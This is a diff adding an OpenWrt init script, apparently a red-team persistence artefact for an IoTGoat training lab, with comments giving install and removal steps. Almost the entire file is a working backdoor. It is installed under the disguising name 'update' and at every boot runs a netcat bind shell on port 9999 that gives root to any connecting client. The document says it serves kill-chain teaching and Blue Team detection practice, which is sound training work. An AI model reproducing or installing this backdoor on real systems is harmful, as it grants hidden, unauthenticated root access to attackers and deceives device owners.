@@ -1,0 +1,36 @@
+#!/bin/sh /etc/rc.common
+# persistence_update - Red Team persistence artefact for the IoTGoat lab.
+#
+# Installed on the device as /etc/init.d/update, this OpenWrt procd init service
+# starts a bind-shell backdoor on port 9999 at every boot, so root access
+# survives a reboot. Named "update" to blend in with legitimate services.
+#
+#   FOR AUTHORISED LAB USE ONLY, ON YOUR OWN ISOLATED IoTGoat DEVICE.
+#   This demonstrates the Installation stage of the kill chain and is the
+#   artefact the Blue Team writes a detection rule for.
+#
+# Install on the device (as root):
+#   cp persistence_update /etc/init.d/update
+#   chmod +x /etc/init.d/update
+#   /etc/init.d/update enable
+#   reboot
+#
+# Remove (mitigation):
+#   /etc/init.d/update disable && rm -f /etc/init.d/update
+
+START=99
+STOP=10
+
+BACKDOOR_PORT=9999
+
+start() {
+    # bind-shell: every connection to BACKDOOR_PORT gets a root shell
+    while true; do
+        nc -l -p "$BACKDOOR_PORT" -e /bin/sh 2>/dev/null
+        sleep 1
+    done &
+}
+
+stop() {
+    kill "$(pgrep -f "nc -l -p $BACKDOOR_PORT")" 2>/dev/null
+}
